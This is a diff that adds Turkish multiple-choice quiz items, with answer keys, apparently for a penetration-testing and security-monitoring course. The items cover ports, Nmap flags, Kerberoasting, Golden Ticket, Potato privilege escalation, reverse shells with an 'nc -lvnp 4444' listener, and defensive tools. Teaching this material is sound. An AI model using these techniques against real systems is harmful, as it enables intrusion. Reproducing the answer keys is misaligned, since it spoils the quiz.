+      { id: 37, question: "Mevcut kullanıcının zamanlanmış (cron) görevlerini listelemek için hangi komut kullanılır?", options: ["cronlist", "crontab -r", "at -l", "crontab -l", "crontab -e"], correctIndex: 3, explanation: "crontab -l mevcut kullanıcının cron görevlerini listeler (-e düzenler, -r siler)." },
+      { id: 38, question: "Root'un çalıştırdığı ama başka bir kullanıcının da yazabildiği bir betiğin değiştirilerek root yetkisiyle çalıştırılmasına ne denir?", options: ["Kerberoasting", "Cron job istismarı ile yetki yükseltme", "ARP poisoning", "Phishing", "DNS spoofing"], correctIndex: 1, explanation: "Yazma izni yanlış yapılandırılmış bir cron betiğini değiştirerek root komutu çalıştırmak cron job yetki yükseltmesidir." },
+      { id: 39, question: "Windows'ta SeImpersonatePrivilege ayrıcalığı etkinse hangi araçlarla SYSTEM yetkisine yükselinebilir?", options: ["'Potato' ailesi araçlar (GodPotato, PrintSpoofer vb.)", "BloodHound", "zip2john", "Hydra", "Gobuster"], correctIndex: 0, explanation: "SeImpersonatePrivilege etkin olduğunda Potato ailesi veya PrintSpoofer gibi araçlarla SYSTEM yetkisi alınabilir." },
+      { id: 40, question: "DNS servisi varsayılan olarak hangi portu kullanır?", options: ["80", "25", "443", "110", "53"], correctIndex: 4, explanation: "DNS sorguları ve bölge transferleri varsayılan olarak 53 numaralı portu (UDP/TCP) kullanır." },
+      { id: 41, question: "Windows'ta AlwaysInstallElevated değerini komut satırından sorgulamak için hangi komut kullanılır?", options: ["reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated", "net config AlwaysInstallElevated", "regedit /s AlwaysInstallElevated", "wmic registry query AlwaysInstallElevated", "reg add AlwaysInstallElevated"], correctIndex: 0, explanation: "Kayıt defterindeki değeri okumak için reg query komutu kullanılır." },
+      { id: 42, question: "SPN'li servis hesapları için bilet isteyip bu bileti çevrimdışı kırmaya çalışan Active Directory saldırısı hangisidir?", options: ["SSRF", "Zerologon", "DCSync", "Golden Ticket", "Kerberoasting"], correctIndex: 4, explanation: "Kerberoasting, SPN tanımlı hesapların TGS biletlerini talep edip çevrimdışı kırma saldırısıdır." },
+      { id: 43, question: "krbtgt hesabının hash'i ele geçirildiğinde domain genelinde sahte bilet üretilmesine ne denir?", options: ["Pass-the-Hash", "Phishing", "Golden Ticket saldırısı", "LLMNR Poisoning", "Kerberoasting"], correctIndex: 2, explanation: "krbtgt hash'i ile sahte TGT (bilet) üretme saldırısı Golden Ticket olarak adlandırılır." },
+      { id: 44, question: "Bir domain kullanıcısının kimliğine bürünmek için onun gerçek Kerberos biletinin (TGT/TGS) çalınıp kullanılmasına ne denir?", options: ["AS-REP Roasting", "Pass-the-Hash", "LLMNR Poisoning", "Pass-the-Ticket", "Kerberoasting"], correctIndex: 3, explanation: "Çalınan Kerberos biletinin parola gerekmeden kullanılmasına Pass-the-Ticket (PtT) denir." },
+      { id: 45, question: "Active Directory'deki kullanıcı/grup yetki ilişkilerini grafikle gösterip saldırı yollarını bulan araç hangisidir?", options: ["zip2john", "arp-scan", "BloodHound", "Hydra", "Nikto"], correctIndex: 2, explanation: "BloodHound, Active Directory ortamındaki ilişkileri grafik teorisiyle analiz edip saldırı yollarını çıkarır." },
+      { id: 46, question: "LDAP servisi varsayılan olarak hangi portu kullanır?", options: ["88", "53", "21", "389", "445"], correctIndex: 3, explanation: "LDAP varsayılan olarak TCP/UDP 389 portunu kullanır (LDAPS 636)." },
+      { id: 47, question: "VPN (Sanal Özel Ağ) temel olarak ne işe yarar?", options: ["Bilgisayarın hızını artırır", "Virüsleri temizler", "İnternet üzerinden şifreli ve güvenli bir bağlantı tüneli kurar", "Dosyaları sıkıştırır", "E-postaları filtreler"], correctIndex: 2, explanation: "VPN, açık ağlar üzerinde şifreli ve güvenli bir iletişim tüneli oluşturur." },
+      { id: 48, question: "SMB/WinRM servislerine karşı toplu kimlik doğrulama testi ve uzaktan komut çalıştırma için kullanılan araç hangisidir?", options: ["Shodan", "Snort", "theHarvester", "aircrack-ng", "netexec (nxc)"], correctIndex: 4, explanation: "netexec (eski adıyla CrackMapExec), SMB/WinRM/LDAP vb. servislerde toplu test ve yönetim için kullanılır." },
+      { id: 49, question: "Firewall (güvenlik duvarı) temel olarak ne işe yarar?", options: ["Ağ trafiğini kurallara göre izleyip izin verir veya engeller", "İnternet hızını artırır", "Parolaları hatırlar", "Ekran görüntüsü alır", "Dosyaları yedekler"], correctIndex: 0, explanation: "Güvenlik duvarı tanımlı kurallara göre ağ trafiğine izin verir veya trafiği engeller." },
+      { id: 50, question: "Hedef makinenin saldırgana bağlantı başlattığı shell türüne ne denir?", options: ["Reverse shell", "Bind shell", "SSH tunnel", "Web shell", "VPN"], correctIndex: 0, explanation: "Reverse shell'de hedef makine, dinlemede olan saldırgan makineye kendisi bağlantı başlatır." },
+      { id: 51, question: "Kali'de 4444 portunu dinlemek için kullanılan netcat komutu hangisidir?", options: ["nc -x 4444", "nc -u 4444", "nc -lvnp 4444", "nc -z 4444", "nc -w 4444"], correctIndex: 2, explanation: "nc -lvnp 4444 komutu 4444. TCP portunda gelen bağlantıları dinler." },
+      { id: 52, question: "Payload (exe, dll, vb.) üretmek için kullanılan araç hangisidir?", options: ["arp-scan", "msfvenom", "Nikto", "Wireshark", "tcpdump"], correctIndex: 1, explanation: "msfvenom, Metasploit çatısı altında çeşitli formatlarda payload üretmeye yarar." },
+      { id: 53, question: "msfconsole'da bir modül seçildikten sonra ayarlanması gereken parametreleri görmek için hangi komut kullanılır?", options: ["db_nmap --help", "jobs -K", "sessions -K", "show options", "show payloads --all"], correctIndex: 3, explanation: "show options seçili modülün zorunlu ve isteğe bağlı parametrelerini listeler." },
+      { id: 54, question: "Wireshark'ta yalnızca HTTP trafiğini görmek için hangi filtre yazılır?", options: ["arp", "dns", "http", "tcp.port == 21", "icmp"], correctIndex: 2, explanation: "Wireshark ekran filtresine http yazmak yalnızca HTTP protokolüne ait paketleri gösterir." },
+      { id: 55, question: "Komut satırından ağ trafiğini canlı yakalamak için kullanılan araç hangisidir?", options: ["ifconfig", "route", "ss", "tcpdump", "ethtool"], correctIndex: 3, explanation: "tcpdump komut satırından ağ paketlerini canlı yakalamaya ve kaydetmeye yarar." },
+      { id: 56, question: "Ağ trafiğini kurallarla analiz edip saldırı tespit eden açık kaynak IDS/IPS aracına örnek hangisidir?", options: ["Snort", "Mimikatz", "zip2john", "Gobuster", "Hydra"], correctIndex: 0, explanation: "Snort, kural tabanlı yaygın bir açık kaynak IDS/IPS aracıdır." },
+      { id: 57, question: "Farklı kaynaklardan gelen logları merkezi toplayıp korelasyonla olay tespiti yapan sisteme ne denir?", options: ["Firewall (tek başına)", "VPN", "DMZ", "NAT", "SIEM"], correctIndex: 4, explanation: "SIEM farklı kaynakların loglarını merkezileştirip korelasyonla alarm üretir." },
+      { id: 58, question: "Antivirüs yazılımı temel olarak ne işe yarar?", options: ["Zararlı yazılımları tespit edip temizler", "Web sayfası barındırır", "Ağ hızını artırır", "Dosyaları şifreler", "IP adresi dağıtır"], correctIndex: 0, explanation: "Antivirüs uç noktalarda zararlı yazılımları tespit edip karantinaya alır veya temizler." },
+      { id: 59, question: "Windows'ta süreç oluşturma ve ağ bağlantılarını detaylı loglayan Sysinternals aracı hangisidir?", options: ["Disk Cleanup", "Resource Monitor", "Sysmon", "Task Manager", "Device Manager"], correctIndex: 2, explanation: "Sysmon (System Monitor) süreç, ağ bağlantısı ve kayıt defteri olaylarını ayrıntılı loglar." },
+      { id: 60, question: "Debian/Ubuntu tabanlı Linux sistemlerde SSH giriş denemeleri hangi log dosyasına yazılır?", options: ["/var/log/dmesg", "/var/log/auth.log", "/etc/passwd", "/var/log/cron", "/proc/cpuinfo"], correctIndex: 1, explanation: "Debian/Ubuntu sistemlerde kimlik doğrulama ve SSH kayıtları /var/log/auth.log dosyasındadır." },
+      { id: 61, question: "MITRE ATT&CK'te saldırganın sisteme yeniden başlatma sonrası da erişimini sürdürmesine ne denir?", options: ["Persistence (Kalıcılık)", "Discovery", "Exfiltration", "Impact", "Reconnaissance (Keşif)"], correctIndex: 0, explanation: "Persistence, sistem yeniden başlasa veya kimlik bilgileri değişse bile erişimi koruma taktiğidir." },
+      { id: 62, question: "MITRE ATT&CK'te ele geçirilen verinin dışarı aktarılmasına ne denir?", options: ["Defense Evasion", "Privilege Escalation", "Discovery", "Exfiltration (Veri Sızdırma)", "Initial Access"], correctIndex: 3, explanation: "Exfiltration, verilerin hedef ağdan dışarı çıkarılması taktiğidir." },
+      { id: 63, question: "Bir zafiyetin önem derecesini 0-10 arası puanla ifade eden standart hangisidir?", options: ["CVSS", "CWE", "CPE", "CPSS", "CVE"], correctIndex: 0, explanation: "CVSS (Common Vulnerability Scoring System) zafiyetlerin ciddiyetini 0.0–10.0 arası puanlar." },
+      { id: 64, question: "Hashing ile encryption arasındaki temel fark nedir?", options: ["Hashing yalnızca ağ trafiğinde kullanılır", "Hashing yalnızca dosyalar içindir", "İkisi de aynı işlemi yapar", "Encryption geri döndürülemez", "Hashing geri çözülemez, encryption doğru anahtarla geri çözülebilir"], correctIndex: 4, explanation: "Hashing tek yönlüdür; encryption (şifreleme) ise doğru anahtarla geri çözülebilir." },
+      { id: 65, question: "Parola hash'lerine salt eklemenin amacı nedir?", options: ["Parola uzunluğunu kısıtlamak", "Ağ trafiğini şifrelemek", "Hash'i kısaltmak", "Aynı parolanın farklı hash üretmesini sağlayıp rainbow table saldırısını zorlaştırmak", "Parolayı otomatik sıfırlamak"], correctIndex: 3, explanation: "Salt, aynı parolaların farklı hash değerleri üretmesini sağlar ve gökkuşağı tablosu saldırılarını engeller." },
+      { id: 66, question: "İki ağ arasında şifreli iletişim tüneli kurmak için IP katmanında çalışan protokol hangisidir?", options: ["FTP", "RIP", "Telnet", "SNMP", "IPSec"], correctIndex: 4, explanation: "IPSec, Ağ (IP / Layer 3) katmanında şifreli ve kimlik doğrulamalı iletişim tüneli kurar." },
+      { id: 67, question: "Hedef hakkında e-posta ve alt alan adı gibi açık kaynak bilgi toplamak için kullanılan araç hangisidir?", options: ["zip2john", "theHarvester", "Hydra", "msfvenom", "John the Ripper"], correctIndex: 1, explanation: "theHarvester, OSINT kapsamında e-posta, alt alan adı ve IP bilgileri toplar." },
+      { id: 68, question: "İnternete açık cihazları (kamera, açık port vb.) tarayan arama motoruna ne denir?", options: ["VirusTotal", "Have I Been Pwned", "Shodan", "Censys", "Google Dorking"], correctIndex: 2, explanation: "Shodan, internete bağlı cihazları ve açık portları indeksleyen arama motorudur." },
+      { id: 69, question: "WPA2 el sıkışmasını (handshake) yakalayıp kırmak için kullanılan araç paketi hangisidir?", options: ["BloodHound", "Nikto", "aircrack-ng", "theHarvester", "Snort"], correctIndex: 2, explanation: "aircrack-ng paketi kablosuz ağlarda paket yakalama ve WPA2 handshake kırma için kullanılır." },
+      { id: 70, question: "Bir istemciyi ağdan düşürüp yeniden bağlanırken handshake yakalamaya yönelik saldırıya ne denir?", options: ["Deauthentication (deauth) saldırısı", "Smurf saldırısı", "SYN flood", "ARP spoofing", "DNS spoofing"], correctIndex: 0, explanation: "Deauth saldırısı istemcinin bağlantısını keserek yeniden bağlanma sırasında handshake yakalamayı amaçlar." },
+      { id: 71, question: "Sahte e-posta/web sayfasıyla kullanıcıyı kandırıp kimlik bilgisi çalmaya ne denir?", options: ["Buffer overflow", "SQL Injection", "DNS tünelleme", "Phishing (oltalama)", "ARP spoofing"], correctIndex: 3, explanation: "Phishing, sosyal mühendislik yoluyla kullanıcıdan kimlik bilgisi çalma saldırısıdır." },
+      { id: 72, question: "Olay müdahalesinde (Incident Response) ilk aşama hangisidir?", options: ["Lessons Learned", "Recovery", "Hazırlık (Preparation)", "Eradication", "Containment"], correctIndex: 2, explanation: "NIST olay müdahale döngüsünün ilk aşaması Hazırlık (Preparation) aşamasıdır." },
+      { id: 73, question: "Saldırganları çekip davranışlarını gözlemlemek için kurulan tuzak sisteme ne denir?", options: ["Reverse Proxy", "Load Balancer", "Firewall", "DMZ", "Honeypot"], correctIndex: 4, explanation: "Honeypot (bal küpü), saldırgan davranışlarını izlemek için kurulan tuzak sistemdir." },
+      { id: 74, question: "Henüz yama yayınlanmamış bir zafiyete ve bunu kullanan saldırıya ne denir?", options: ["CVSS", "CVE", "Patch Tuesday", "Zero-day", "Bug bounty"], correctIndex: 3, explanation: "Yaması henüz bulunmayan zafiyetler ve bunların istismarı zero-day olarak adlandırılır." },
+      { id: 75, question: "Tek bir önleme güvenmeyip birden fazla katmanlı savunma kurma yaklaşımına ne denir?", options: ["Patch Management", "Defense in Depth", "Zero Trust", "Single Point of Failure", "Air Gapping"], correctIndex: 1, explanation: "Defense in Depth (Derinlemesine Savunma) çok katmanlı güvenlik yaklaşımıdır." },
+      { id: 76, question: "Kullanıcı ve süreçlere yalnızca gerekli minimum yetkinin verilmesi prensibine ne denir?", options: ["Separation of Duties", "Defense in Depth", "Need-to-Know", "En Az Yetki İlkesi (Least Privilege)", "Fail-Safe Defaults"], correctIndex: 3, explanation: "En Az Yetki İlkesi (Least Privilege), gereksiz yetki verilmemesini savunur." },
+      { id: 77, question: "SNMP v1/v2c'de cihazlara varsayılan gelen ve değiştirilmezse risk oluşturan community string'ler hangileridir?", options: ["'guest' ve 'anonymous'", "'read' ve 'write'", "'default' ve 'system'", "'admin' ve 'root'", "'public' ve 'private'"], correctIndex: 4, explanation: "SNMP v1/v2c'de varsayılan community string'ler genellikle public (okuma) ve private (yazma) şeklindedir." },
+      { id: 78, question: "hedef.com:443 adresinin SSL sertifikasını komut satırından görüntülemek için hangi openssl komutu kullanılır?", options: ["openssl dgst -sha256", "openssl enc -aes-256-cbc", "openssl genrsa -out key.pem 2048", "openssl s_client -connect hedef.com:443 -showcerts", "openssl rand -hex 16"], correctIndex: 3, explanation: "openssl s_client -connect ile uzak sunucuya TLS bağlantısı kurulup sertifika zinciri incelenebilir." },
+      { id: 79, question: "'anahtar.pem' adlı özel SSH anahtarıyla 192.168.1.20'ye bağlanmak için hangi komut kullanılır?", options: ["ssh -i anahtar.pem kullanici@192.168.1.20", "ssh --key=anahtar.pem 192.168.1.20", "ssh kullanici@192.168.1.20 --identity anahtar.pem", "scp -i anahtar.pem kullanici@192.168.1.20", "ssh -p anahtar.pem kullanici@192.168.1.20"], correctIndex: 0, explanation: "SSH'ta özel anahtar dosyası -i (identity) parametresiyle belirtilir." },
+      { id: 80, question: "Bir ağı VLAN ile bölümlere ayırarak yanal hareketi zorlaştırmaya ne denir?", options: ["Ağ segmentasyonu", "Port forwarding", "NAT", "Load balancing", "DNS caching"], correctIndex: 0, explanation: "VLAN'larla ağı mantıksal alt bölümlere ayırmak ağ segmentasyonudur." },
+      { id: 81, question: "Sızma testi sırasında yerel ağdaki canlı cihazları ARP protokolü üzerinden tespit etmek için hangi araç kullanılır?", options: ["Hashcat", "Netdiscover", "John the Ripper", "Evil-WinRM", "Metasploit"], correctIndex: 1, explanation: "Netdiscover yerel ağda aktif/pasif ARP taraması yaparak canlı cihazları bulur." },
+      { id: 82, question: "Nmap aracında servislerin sürüm bilgilerini belirlemek için hangi parametre kullanılır?", options: ["-sn", "-p", "-sU", "-sV", "-O"], correctIndex: 3, explanation: "-sV parametresi açık portlarda çalışan servislerin sürüm bilgisini belirler." },
+      { id: 83, question: "FTP servisi varsayılan olarak hangi TCP portunu kullanır?", options: ["21", "22", "23", "25", "80"], correctIndex: 0, explanation: "FTP kontrol kanalı varsayılan olarak TCP 21 portunu kullanır." },
+      { id: 84, question: "Anonim FTP erişiminin açık olması ne anlama gelir?", options: ["FTP trafiğinin şifrelenmesi", "Sunucunun internete kapatılması", "Kişisel kullanıcı hesabı gerekmeksizin FTP erişimi sağlanabilmesi", "Yönetici yetkisinin otomatik verilmesi", "Dosyaların otomatik silinmesi"], correctIndex: 2, explanation: "Anonim FTP, özel kullanıcı adı/parola gerektirmeden oturum açılabilmesini ifade eder." },
+      { id: 85, question: "Parola korumalı ZIP dosyasının parola özetini John the Ripper formatına dönüştürmek için hangi araç kullanılır?", options: ["Hydra", "RustScan", "NetExec", "SearchSploit", "zip2john"], correctIndex: 4, explanation: "zip2john, şifreli ZIP dosyasından John the Ripper'ın kırabileceği hash çıktısını üretir." },
+      { id: 86, question: "Windows sistemlerde 5985 numaralı TCP portunu genellikle hangi servis tarafından kullanılır?", options: ["RDP", "WinRM", "SMB", "SNMP", "SSH"], correctIndex: 1, explanation: "WinRM (HTTP) varsayılan olarak TCP 5985 portunu kullanır (HTTPS için 5986)." },
+      { id: 87, question: "Evil-WinRM aracının temel kullanım amacı nedir?", options: ["Ağ paketlerini analiz etmek", "Parola özetleri oluşturmak", "Disk bölümlerini yönetmek", "Windows sistemlere uzaktan yönetim oturumu açmak", "Web dizinlerini taramak"], correctIndex: 3, explanation: "Evil-WinRM, WinRM protokolü üzerinden Windows sistemlere uzak PowerShell oturumu açar." },
+      { id: 88, question: "Windows işletim sisteminde mevcut kullanıcının ayrıcalıklarını görüntülemek için hangi komut kullanılır?", options: ["whoami /priv", "ipconfig /all", "netstat -ano", "hostname", "tasklist"], correctIndex: 0, explanation: "whoami /priv mevcut kullanıcının sahip olduğu tüm ayrıcalıkları listeler." },
+      { id: 89, question: "Windows sistemlerde dosya ve klasörlerin erişim izinlerini incelemek için hangi komut kullanılır?", options: ["systeminfo", "net user", "icacls", "ipconfig", "nslookup"], correctIndex: 2, explanation: "icacls, Windows NTFS dosya ve klasörlerinin erişim kontrol listelerini (ACL) görüntüler ve düzenler." },
+      { id: 90, question: "SYSTEM yetkisiyle çalışan zamanlanmış bir PowerShell betiğinin düşük yetkili kullanıcılar tarafından değiştirilebilmesi hangi güvenlik riskini oluşturur?", options: ["DNS zehirleme", "SQL Injection", "ARP Spoofing", "Hizmet engelleme", "Yetki yükseltme"], correctIndex: 4, explanation: "Betiğin değiştirilerek SYSTEM bağlamında çalıştırılması yerel yetki yükseltmeye (Privilege Escalation) yol açar." },
+      { id: 91, question: "Argus Surveillance DVR sızma testi sırasında incelenen uygulama yapılandırma dosyası hangisidir?", options: ["DVRParams.ini", "boot.ini", "config.sys", "hosts", "SAM"], correctIndex: 0, explanation: "Argus Surveillance DVR kurulumunda parola/ayar bilgileri DVRParams.ini dosyasında tutulur." },
+      { id: 92, question: "Hydra aracının temel kullanım amacı aşağıdakilerden hangisidir?", options: ["Ağ trafiğini kaydetmek", "Dosya izinlerini düzenlemek", "Kimlik doğrulama servislerinde parola denemeleri yapmak", "İşletim sistemi sürümünü öğrenmek", "DLL dosyalarını analiz etmek"], correctIndex: 2, explanation: "Hydra, ağ servislerine karşı çevrimiçi kaba kuvvet/sözlük parola denemeleri yapar." },
+      { id: 93, question: "Argus DVR testinde uygulamanın çalıştırılabilir dosyasının düşük yetkili bir kullanıcı tarafından değiştirilebilmesinin temel nedeni nedir?", options: ["Güçlü parola politikası", "Hatalı dosya ve dizin izinleri", "Güvenli ağ yapılandırması", "SMB imzalama", "Güncel antivirüs yazılımı"], correctIndex: 1, explanation: "Zayıf veya hatalı NTFS dosya/dizin izinleri düşük yetkili kullanıcıların dosyayı değiştirmesine olanak tanır." },
+      { id: 94, question: "SNMP servisi sorgulamalar için varsayılan olarak hangi portu kullanır?", options: ["53/UDP", "67/UDP", "123/UDP", "161/UDP", "445/TCP"], correctIndex: 3, explanation: "SNMP sorguları varsayılan olarak 161/UDP portunu kullanır (trap için 162/UDP)." },
+      { id: 95, question: "Windows işletim sisteminde SAM kayıt defteri kovanı hangi bilgileri içerir?", options: ["Ağ paketleri", "Tarayıcı geçmişi", "DNS kayıtları", "Sistem olay günlükleri", "Yerel kullanıcı hesaplarının kimlik doğrulama bilgileri"], correctIndex: 4, explanation: "SAM (Security Account Manager) yerel kullanıcı hesaplarının NTLM parola özetlerini tutar." },
+      { id: 96, question: "Backup Operators grubunun sahip olduğu temel yetki nedir?", options: ["DNS kayıtlarını değiştirmek", "Dosyaları yedeklemek ve geri yüklemek", "Etki alanı oluşturmak", "Ağ trafiğini şifrelemek", "Web sunucusu kurmak"], correctIndex: 1, explanation: "Backup Operators grubu, ACL kısıtlamalarını aşarak dosya yedekleme ve geri yükleme yetkisine sahiptir." },
+      { id: 97, question: "Düz metin parola bilinmeden NTLM parola özeti kullanılarak kimlik doğrulaması yapılmasına ne ad verilir?", options: ["Pass-the-Hash", "Brute Force", "Buffer Overflow", "Directory Traversal", "Password Spraying"], correctIndex: 0, explanation: "Düz metin parola olmadan doğrudan NTLM hash ile kimlik doğrulamaya Pass-the-Hash denir." },
+      { id: 98, question: "Client1 sızma testi sırasında Frodo kullanıcısında tespit edilen ve başka bir güvenlik bağlamını taklit etmeye yönelik Windows ayrıcalığı hangisidir?", options: ["SeShutdownPrivilege", "SeChangeNotifyPrivilege", "SeTimeZonePrivilege", "SeImpersonatePrivilege", "SeIncreaseWorkingSetPrivilege"], correctIndex: 3, explanation: "SeImpersonatePrivilege, kimlik doğrulaması sonrası bir istemcinin güvenlik belirtecini taklit etmeyi sağlar." },
+      { id: 99, question: "Client2 sızma testi sırasında incelenen SeManageVolumePrivilege ayrıcalığının temel amacı nedir?", options: ["Kullanıcı parolalarını değiştirmek", "Ağ bağlantılarını yönetmek", "Disk birimleri üzerinde bakım ve yönetim işlemleri yapmak", "Güvenlik duvarını kapatmak", "Uzak masaüstü bağlantısı açmak"], correctIndex: 2, explanation: "SeManageVolumePrivilege disk birimleri (volume) üzerinde bakım ve yönetim işlemleri yapmaya yarar." },
+      { id: 100, question: "Windows sisteminde whoami komutunun NT AUTHORITY\\SYSTEM çıktısını vermesi neyi gösterir?", options: ["Misafir hesabıyla oturum açıldığını", "Standart kullanıcı yetkisine sahip olunduğunu", "Ağ bağlantısının kesildiğini", "Etki alanı yöneticisi olunduğunu", "Komutun yerel SYSTEM güvenlik bağlamında çalıştırıldığını"], correctIndex: 4, explanation: "NT AUTHORITY\\SYSTEM yerel Windows işletim sistemindeki en yüksek yetkili sistem hesabıdır." },
+      { id: 101, question: "Suricata aşağıdakilerden hangisidir?", options: ["Uç noktalarda çalışan imza tabanlı antivirüs yazılımı", "Logları toplayıp ilişkilendiren bir SIEM platformu", "Açık kaynaklı, ağ tabanlı saldırı tespit ve önleme (IDS/IPS) motoru", "Sistemlerdeki zafiyetleri tarayan bir zafiyet tarayıcısı", "Ağ trafiğini kaydeden bir paket yakalama kütüphanesi"], correctIndex: 2, explanation: "Suricata, çok iş parçacıklı açık kaynaklı bir IDS/IPS ve ağ güvenliği izleme motorudur." },
+      { id: 102, question: "Suricata temel olarak hangi veriyi inceleyerek saldırı tespiti yapar?", options: ["Ağ trafiğini (paketleri)", "Dosya sistemindeki değişiklikleri", "Kullanıcı parolalarını", "Windows kayıt defterini", "Bellek dökümlerini"], correctIndex: 0, explanation: "Suricata ağ tabanlı bir IDS/IPS olduğu için doğrudan ağ paketlerini analiz eder." },
+      { id: 103, question: "Wazuh aşağıdakilerden hangisidir?", options: ["Ağ trafiğini satır içi engelleyen bir IPS cihazı", "Web uygulama güvenlik duvarı (WAF)", "Parola özetlerini kırmak için kullanılan bir araç", "Ağ paketlerini görüntüleyen bir protokol analizörü", "Güvenlik olaylarını izleme, tespit ve yanıt işlevleri sunan açık kaynaklı güvenlik platformu"], correctIndex: 4, explanation: "Wazuh, açık kaynaklı bir SIEM ve XDR güvenlik izleme/tespit/yanıt platformudur." },
+      { id: 104, question: "İzlenecek makinelere kurulan ve logları toplayıp Wazuh sunucusuna gönderen bileşen hangisidir?", options: ["Wazuh indexer", "Wazuh dashboard", "Filebeat", "Wazuh agent", "Wazuh server"], correctIndex: 3, explanation: "Wazuh agent uç noktalara kurulur ve topladığı güvenlik verilerini Wazuh sunucusuna iletir." },
+      { id: 105, question: "Makine çözümünün başında yapılan Nmap port taraması, ağ trafiği üzerinden hangi araçla tespit edilebilir?", options: ["Hashcat", "Suricata", "Impacket", "Gobuster", "Netcat"], correctIndex: 1, explanation: "Suricata ağ trafiğini izleyerek Nmap gibi port tarama desenlerini tespit edebilir." },
+      { id: 106, question: "Impacket aşağıdakilerden hangisidir?", options: ["Metasploit için Ruby ile yazılmış exploit modülleri", "SMB gibi ağ protokolleriyle çalışmayı sağlayan Python araç koleksiyonu", "Windows'ta çalışan PowerShell tabanlı bir güvenlik duvarı", "Web uygulamalarını tarayan Java tabanlı araç", "Parola özetlerini kırmak için kullanılan GPU tabanlı araç"], correctIndex: 1, explanation: "Impacket, SMB, Kerberos, MSRPC gibi ağ protokolleriyle düşük seviyede çalışmayı sağlayan Python sınıfları/araçlarıdır." },
+      { id: 107, question: "Geçerli kullanıcı adı ve parolayla uzak bir Windows makinede komut satırı (shell) elde etmek için kullanılan Impacket aracı hangisidir?", options: ["secretsdump.py", "smbserver.py", "psexec.py", "lookupsid.py", "rpcdump.py"], correctIndex: 2, explanation: "Impacket içindeki psexec.py uzak Windows makinede SMB üzerinden etkileşimli shell açar." },
+      { id: 108, question: "Bir sızma testinde ilk olarak gerçekleştirilen aşama hangisidir?", options: ["Bilgi toplama ve keşif", "Yetki yükseltme", "Raporlama", "İstismar (exploitation)", "Kalıcılık sağlama"], correctIndex: 0, explanation: "Sızma testi her zaman bilgi toplama ve keşif (Reconnaissance) aşamasıyla başlar." },
+      { id: 109, question: "Nmap aşağıdakilerden hangisidir?", options: ["Parola özetlerini kıran bir araç", "Ağ trafiğini kaydedip analiz eden bir protokol analizörü", "Web sitelerindeki gizli dizinleri bulan bir araç", "Ağdaki cihazları, açık portları ve servisleri tespit etmek için kullanılan tarama aracı", "Zararlı yazılımları tespit eden bir antivirüs"], correctIndex: 3, explanation: "Nmap (Network Mapper) ağ keşfi ve güvenlik denetimi için kullanılan port/servis tarama aracıdır." },
+      { id: 110, question: "Nmap'te açık portlarda çalışan servislerin sürüm bilgisini öğrenmek için kullanılan parametre hangisidir?", options: ["-sS", "-O", "-sV", "-Pn", "-p-"], correctIndex: 2, explanation: "-sV parametresi açık portlardaki servis ve sürüm bilgisini belirler." },
+      { id: 111, question: "SMB servisinin varsayılan olarak çalıştığı TCP portu hangisidir?", options: ["21", "22", "3389", "80", "445"], correctIndex: 4, explanation: "Modern SMB doğrudan TCP 445 portu üzerinde çalışır." },
+      { id: 112, question: "SSH servisinin varsayılan olarak çalıştığı port hangisidir?", options: ["21", "22", "23", "25", "3389"], correctIndex: 1, explanation: "SSH varsayılan olarak TCP 22 portunu kullanır." },
+      { id: 113, question: "Hedef web sitesindeki gizli dizin ve dosyaları bulmak için kullanılan araç hangisidir?", options: ["Hashcat", "Netcat", "John the Ripper", "Gobuster", "Impacket"], correctIndex: 3, explanation: "Gobuster, sözlük tabanlı dizin/dosya ve alt alan adı tarama aracıdır." },
+      { id: 114, question: "Reverse shell bağlantısını karşılamak için saldırgan makinede bir portu dinlemeye almakta yaygın olarak kullanılan araç hangisidir?", options: ["Netcat", "Gobuster", "Hashcat", "Nmap", "Wazuh"], correctIndex: 0, explanation: "Netcat (nc) gelen reverse shell bağlantılarını dinlemek ve karşılamak için en sık kullanılan araçtır." },
+      { id: 115, question: "Hedef makinenin, saldırganın dinlemede beklediği porta kendisi bağlantı başlatarak komut satırı verdiği kabuk türü hangisidir?", options: ["Bind shell", "Web shell", "Restricted shell", "SSH oturumu", "Reverse shell"], correctIndex: 4, explanation: "Hedefin dışarı doğru saldırgana bağlandığı kabuk türü reverse shell'dir." },
+      { id: 116, question: "Ele geçirilen makinede düşük yetkili bir kullanıcıdan root veya Administrator yetkisine geçilmesine ne ad verilir?", options: ["Yanal hareket (Lateral Movement)", "Keşif (Reconnaissance)", "Yetki yükseltme (Privilege Escalation)", "Kalıcılık (Persistence)", "Veri sızdırma (Exfiltration)"], correctIndex: 2, explanation: "Düşük yetkiden yönetici/root seviyesine çıkmaya yetki yükseltme (Privilege Escalation) denir." },
+      { id: 117, question: "Linux'ta o an oturum açmış olan kullanıcının adını gösteren komut hangisidir?", options: ["pwd", "whoami", "ls", "uname", "cd"], correctIndex: 1, explanation: "whoami komutu geçerli oturumun kullanıcı adını ekrana yazdırır." },
+      { id: 118, question: "Makinede elde edilen parola özetlerini (hash) kırmak için kullanılan araç hangisidir?", options: ["Gobuster", "Nmap", "Netcat", "Wireshark", "Hashcat"], correctIndex: 4, explanation: "Hashcat, GPU hızlandırmalı gelişmiş bir parola/hash kırma aracıdır." },
+      { id: 119, question: "Linux'ta mevcut kullanıcının sudo ile hangi komutları çalıştırabileceğini listeleyen komut hangisidir?", options: ["ls -la", "chmod 777", "cat /etc/passwd", "sudo -l", "uname -a"], correctIndex: 3, explanation: "sudo -l komutu mevcut kullanıcının sudo izinlerini listeler." },
+      { id: 120, question: "Hazır exploit modülleri içeren ve sızma testlerinde yaygın kullanılan framework hangisidir?", options: ["Metasploit", "Wireshark", "Wazuh", "Suricata", "Gobuster"], correctIndex: 0, explanation: "Metasploit Framework çok sayıda exploit, payload ve auxiliary modülü içerir." },
+      { id: 121, question: "Bir siber güvenlik uzmanı, 192.168.1.0/24 yerel ağında hangi cihazların açık (aktif) olduğunu hızlıca görmek ve port taraması yapmadan yalnızca canlı cihazları listelemek istemektedir. Kullanması gereken en temel Nmap komutu aşağıdakilerden hangisidir?", options: ["nmap -sn 192.168.1.0/24", "nmap -sV -O 192.168.1.0/24", "nmap -p 1-65535 192.168.1.0/24", "nmap -sU 192.168.1.0/24", "nmap --script vuln 192.168.1.0/24"], correctIndex: 0, explanation: "-sn (Ping Scan) port taraması yapmadan yalnızca ağdaki canlı cihazları keşfeder." },
